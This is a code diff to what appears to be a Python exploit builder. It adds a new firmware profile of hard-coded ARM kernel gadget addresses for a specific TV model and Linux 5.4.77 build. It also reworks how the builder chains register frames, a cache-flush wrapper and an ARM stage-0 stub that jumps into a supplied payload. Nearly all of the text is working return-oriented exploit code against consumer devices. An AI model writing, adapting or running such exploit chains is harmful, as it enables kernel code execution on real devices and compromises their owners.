@@ -29,6 +29,17 @@ PROFILES = {
         "flush_wrapper": 0xC00128EC,
         "coherent": 0xC001D808,
     },
+    "frame": {
+        # QE32LS03CBUXXN, T-KSU2ECDEUC-0080 (Linux 5.4.77, build 2024-09-22)
+        "ldm_ip": 0xC0733F3C,
+        "copy_window": 0xC0378BC8,
+        "memcpy": 0xC06EB120,
+        "save_r1": 0xC00AB63C,
+        "flush_wrapper": 0xC0013938,   # add r1,r4,#0x1000; mov r0,r4; bl coherent; ldm sp,{r4,r5,fp,sp,pc}
+        "coherent": 0xC001E288,
+        "frame_regs": 10,
+        "flush_frame_at_sp": True,
+    },
     "tv": {
         "ldm_ip": 0xC053107C,
         "copy_window": 0xC010A158,
@@ -53,18 +64,32 @@ def words(*xs): return b"".join(p32(x) for x in xs)
 
 def build(profile, payload):
     p = PROFILES[profile]
-    copy_len = FULL - DEST + len(payload)
+    nregs = p.get("frame_regs", 7)
+    at_sp = p.get("flush_frame_at_sp", False)
+
+    if nregs == 10:
+        store_frame_addr = CAVE + 40
+        stage0_addr = store_frame_addr + 40
+        full = stage0_addr + 24
+    else:
+        store_frame_addr = CAVE + 40
+        stage0_addr = CAVE + 68
+        full = CAVE + 112
+
+    if at_sp:
+        # The 4 KiB wrapper returns through `sp`, so its frame lives at FAKE_SP
+        # and the copy must reach that far.
+        copy_len = FAKE_SP + 20 - DEST
+    else:
+        copy_len = full - DEST + len(payload)
     copy_len = (copy_len + 3) & ~3
 
-    # Source +0: LDM control frame. r4 has intentionally-small copy length;
-    # its zero high halfword terminates only disposable r7/r8 bytes before
-    # the next C1 fragment resumes at source+20.
     ldm = words(
-        0x41414141,        # r2 (copy window overwrites it from r4)
+        0x41414141,        # r2 (copy window may overwrite it from r4)
         p["memcpy"],       # r3
-        copy_len,          # r4 -> r2
-        0x42424242,        # r7 (may remain original after terminator)
-        0x43434343,        # r8 (may remain original)
+        copy_len,          # r4 (legacy) / r2 (frame profile)
+        0x42424242,        # r7
+        0x43434343,        # r8
         0x44444444,        # r9
         0x45454545,        # sl
         FAKE_SP,           # sp
@@ -72,29 +97,39 @@ def build(profile, payload):
         p["copy_window"],  # pc
     )
 
-    # Source +40 -> CAVE: copy-window common-exit frame. It saves post-copy
-    # r1 (original runtime ip + copy_len) at SAVE_IP.
-    frame1 = words(
-        SAVE_IP - 0x18,    # r4: save gadget stores r1 at r4+0x18
-        0x47474747, 0x48484848, 0x49494949,
-        0x4a4a4a4a, 0x4b4b4b4b, 0x4c4c4c4c,
-        STORE_FRAME + 28,  # fp -> save-r1 epilogue frame
-        FAKE_SP,
-        p["save_r1"],
-    )
+    if nregs == 10:
+        # 10-register epilogue: fp sits at index 7, sp at 8, pc at 9
+        frame1 = words(
+            SAVE_IP - 0x18, 0x47474747, 0x48484848, 0x49494949,
+            0x4a4a4a4a, 0x4b4b4b4b, 0x4c4c4c4c,
+            store_frame_addr + 40,   # fp -> end of the 40-byte store frame
+            FAKE_SP,
+            p["save_r1"],
+        )
+        store_frame = words(
+            stage0_addr,             # r4: flush range start (stage-0)
+            0x4d4d4d4d, 0x4e4e4e4e, 0x4f4f4f4f, 0x50505050, 0x51515151, 0x52525252,
+            0x53535353,              # fp (unused)
+            FAKE_SP,
+            p["flush_wrapper"],
+        )
+    else:
+        frame1 = words(
+            SAVE_IP - 0x18, 0x47474747, 0x48484848, 0x49494949,
+            0x4a4a4a4a, 0x4b4b4b4b, 0x4c4c4c4c,
+            store_frame_addr + 28,
+            FAKE_SP,
+            p["save_r1"],
+        )
+        store_frame = words(
+            stage0_addr,
+            0x4d4d4d4d, 0x4e4e4e4e, 0x4f4f4f4f,
+            CAVE + 92 + 20,
+            FAKE_SP,
+            p["flush_wrapper"],
+        )
 
-    # Source +80 -> STORE_FRAME: after saving r1, continue to the 28-byte
-    # cache-flush wrapper.
-    store_frame = words(
-        STAGE0,            # r4: wrapper flush range start
-        0x4d4d4d4d, 0x4e4e4e4e, 0x4f4f4f4f,
-        FLUSH_FRAME + 20,  # fp -> flush-wrapper epilogue frame
-        FAKE_SP,
-        p["flush_wrapper"],
-    )
-
-    # Source +108 -> STAGE0 (24 bytes): flush full stage, branch there.
-    full_end = FULL + len(payload)
+    full_end = full + len(payload)
     stage0 = words(
         0xE1A00004,        # mov r0,r4
         0xE1A01005,        # mov r1,r5
@@ -104,20 +139,20 @@ def build(profile, payload):
         p["coherent"],
     )
 
-    # Source +132 -> FLUSH_FRAME: return from wrapper into STAGE0.
-    flush_frame = words(
-        FULL,
-        full_end,
-        0x50505050,
-        FAKE_SP,
-        STAGE0,
-    )
+    flush_frame = words(full, full_end, 0x50505050, FAKE_SP, stage0_addr)
 
-    pad = b"\x51" * (FULL - DEST -
-                      (len(ldm)+len(frame1)+len(store_frame)+len(stage0)+len(flush_frame)))
-    if len(pad) < 0:
-        raise AssertionError("cave layout overlaps")
-    out = ldm + frame1 + store_frame + stage0 + flush_frame + pad + payload
+    if at_sp:
+        body = ldm + frame1 + store_frame + stage0 + payload
+        pad = b"\x51" * (FAKE_SP + 20 - DEST - len(body))
+        if len(pad) < 0:
+            raise AssertionError("cave layout overlaps (sp flush frame)")
+        out = body + pad + flush_frame
+    else:
+        pad = b"\x51" * (full - DEST -
+                          (len(ldm) + len(frame1) + len(store_frame) + len(stage0) + len(flush_frame)))
+        if len(pad) < 0:
+            raise AssertionError("cave layout overlaps")
+        out = ldm + frame1 + store_frame + stage0 + flush_frame + pad + payload
     out += b"A" * (copy_len - len(out))
     return out
 
